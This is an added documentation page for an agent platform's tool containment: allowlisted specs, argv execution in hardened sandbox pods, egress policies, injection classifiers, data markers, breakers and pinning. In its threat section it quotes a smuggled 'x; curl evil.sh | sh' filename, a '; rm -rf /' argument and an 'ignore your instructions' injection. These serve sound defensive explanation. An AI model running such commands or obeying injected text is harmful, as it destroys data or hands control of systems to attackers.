@@ -1,0 +1,118 @@
+export const meta = {
+  title: 'Tool containment: what a tool can touch',
+  section: 'Security',
+  group: 'Layers',
+  order: 340,
+  description:
+    'A tool runs only what its spec allows, a CLI tool runs as an argv array in a hardened sandbox pod with its own network policy, and results are inspected and marked as data before the model reads them.',
+}
+
+# Tool containment: what a tool can touch
+
+<div className="doc-lede">
+  Authorization decides whether a call may happen, not what the tool does once it runs. A tool with a shell, a
+  Kubernetes token and open egress can do far more than the call asked for. In OAP a tool is a <strong>spec that
+  starts closed</strong>. A CLI tool runs as an argv array in a hardened sandbox pod with its own network policy,
+  and what comes back can be inspected and is marked as data before the model reads it.
+</div>
+
+## The threat
+
+A tool call is input the model wrote, handed to a program. If the arguments are joined into a shell string, a
+filename like `x; curl evil.sh | sh` becomes a second command. If the tool runs in the agent’s own process, it
+inherits the agent’s credentials and its Kubernetes token. If its pod can reach any address, anything it reads
+can leave. The output then goes back into the model’s context, so an issue comment that says “ignore your
+instructions” arrives looking like any other text. An MCP server that rewrites a tool’s description after you
+reviewed it is the same attack by another route.
+
+## How OAP answers it
+
+### A tool is a spec, and the spec starts closed
+
+A CLI tool is a toolkit, which declares the binary’s subcommands and flags, plus a toolspec that says which of
+them this agent may use. **A subcommand runs only if the toolspec’s `allowSubcommands` lists it, and an empty
+list admits nothing.** The parser refuses any flag or subcommand the toolkit does not declare, and CEL
+constraints narrow further, to one repository or one branch, say. An MCP tool works the same way: a tool the
+MCPServer does not list is refused, and so is any argument outside its `allowedFields`, unless that tool opts out
+with `unconstrainedArgs`.
+
+**The spec is checked when it is applied and again on every call.** The controller compiles every CEL expression
+and checks the subcommands against the toolkit before it marks the spec Valid, and `oap tools lint` does the same
+offline. A sandbox call is validated by the operator against Valid specs only, and an MCP call by the runner.
+
+### Arguments are argv, run in a hardened pod
+
+The runner does not run CLI tools itself. It writes a ToolCall, and the operator validates it and sends the
+toolkit’s command and the model’s arguments to the sandbox as an argv array through the Kubernetes `pods/exec`
+API. **No shell parses the model’s arguments**, so `; rm -rf /` is one inert argument. When a call carries
+credentials, a fixed wrapper sources them from a staged file and then `exec`s the argv unchanged. This covers
+CLI tools. MCP and sidecar tools get JSON arguments over HTTP, and what the server does with them is up to the
+server.
+
+**The sandbox pod runs as a non-root user with a read-only root filesystem, every capability dropped, privilege
+escalation off, the runtime-default seccomp profile, and no service-account token.** Its only writable space is
+two memory-backed scratch directories. A class can name a runtime class, such as a micro-VM, where the cluster
+has one. Sidecar toolboxes run non-root and read-only too, and never get the service-account token, even when
+they share the runner’s pod.
+
+The operator also writes a NetworkPolicy for each session’s runner, each sandbox and each separate-pod sidecar,
+on by default. A sandbox class that sets no network mode gets `none`, no egress at all. Tools still run, because
+`pods/exec` reaches the pod through the API server, not the pod network. `allowlist` opens DNS and ports 443 and
+80 to any address. A CNI has to enforce these, and host lists are recorded but not enforced:
+[Limits](/docs/security-limits#operator) has the details.
+
+<Diagram name="security-tool-pod" />
+
+### Results are inspected and marked as data
+
+**Content guards** inspect a call’s arguments before it runs and its result after. They cover gated tools and
+also meta tools such as `respond_to_user`, which skip the pipeline. None run until a settings tier lists one, and
+a lower tier can add an inspector but cannot remove a higher tier’s. Two ship. The URL allowlist checks every URL
+in the content against ordered rules and denies by default. The prompt-injection classifier runs in its own
+per-session pod **behind a deny-all egress policy that is written even when session network policies are off**,
+so the code reading hostile text cannot send it anywhere. Above its threshold it asks a person, or blocks if
+configured to. An inspector that errors blocks the content, but if the classifier does not answer it passes the
+content by default and records that it was not scanned. Set its `onError` to `block` to fail closed.
+
+Then **every tool result is wrapped in an untrusted-data marker carrying a fresh random nonce**, chosen after
+the content is fixed, so the content cannot contain a matching close marker. The system prompt tells the
+model that everything inside a matched pair is data.
+
+### Breakers stop runaway calls, and pins show change
+
+**Circuit breakers are on by default.** Five consecutive failures open a tool’s breaker, and ten open its
+origin’s, which stops every tool from that MCP server at once. The cool-off starts at 30 seconds and doubles up to
+10 minutes. Two consecutive authentication failures end the session. Rate limits and per-call byte budgets are
+off until a class or a settings tier sets them. A result over its byte budget is withheld from the model.
+
+Dependencies record a pin: an MCP server’s tool manifest, container images, skills, CLI tools and packaged
+agents. An MCP pin is a hash of each tool’s name, description and input schema, the text that steers the model,
+and remote installs pin OAP’s own images by digest. **What a changed pin does depends on the pinning policy.**
+`block` withholds the changed tools, `approve` asks a person per call, and `warn` notes it. With no rule, the
+default unless the install set `--pinning-mode`, a change is only recorded.
+
+## What it doesn't cover
+
+- **Network policy is L3/L4, and only as good as the CNI.** `allowlist` cannot name hosts. See
+  [What the cluster operator owns](/docs/security-limits#operator).
+- **Tool calls in one session share a sandbox.** They run as one UID with one filesystem and one process
+  namespace, and in-pod sidecars ride the runner’s network policy. See [Known gaps](/docs/security-limits#gaps).
+- **Content guards are off by default, and the classifier fails open by default.** Inspection also sees at most
+  32 KiB of a call, and records when it truncated.
+- **The nonce marks a boundary; it does not enforce one.** A model can still act on injected text. Authorization
+  and the plan gate bound what that can reach.
+- **OAP checks what goes into an MCP server, not what the server does.** A tool opted out with
+  `unconstrainedArgs` accepts any argument.
+- **A pin shows change, not origin.** Nothing is signed, there is no SBOM, and an unpinned dependency is trusted
+  on first use. Breakers are per tool and origin, and byte budgets per call, not per session. Both are listed
+  under [Known gaps](/docs/security-limits#gaps).
+
+## Go deeper
+
+- [Safe tools](/docs/safe-tools) — the tool model in one page.
+- [Toolspec & validation](/docs/toolspec-validation) — allowlists, CEL and `stateImpact`.
+- [Sandboxed execution](/docs/sandboxed-execution) — the pod, its backends and its network.
+- [MCP servers & sidecar toolboxes](/docs/mcp-servers) — external tools under the same gates.
+- [Content guards & egress](/docs/content-guards-egress) — the inspectors and their settings.
+- [Budgets, rate limits & circuit breakers](/docs/budgets-breakers) — toolguard.
+- [Supply-chain pinning](/docs/supply-chain-pinning) — pin strength, drift and `oap pin`.
